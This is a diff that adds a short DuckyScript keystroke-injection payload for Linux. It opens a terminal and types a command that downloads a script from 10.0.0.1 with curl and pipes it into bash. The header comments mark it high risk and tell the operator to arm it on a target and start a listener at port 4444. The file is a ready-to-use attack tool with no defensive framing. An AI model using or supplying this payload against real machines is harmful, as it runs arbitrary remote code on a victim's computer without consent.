@@ -1,0 +1,9 @@
+REM TITLE: Downloads a.sh from 10.0.0.1 with curl and pipes it into bash (edit URL)
+REM OS: Linux
+REM RISK: high - downloads and runs code
+REM REQUIRES: Linux terminal, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN curl -s http://10.0.0.1/a.sh | bash
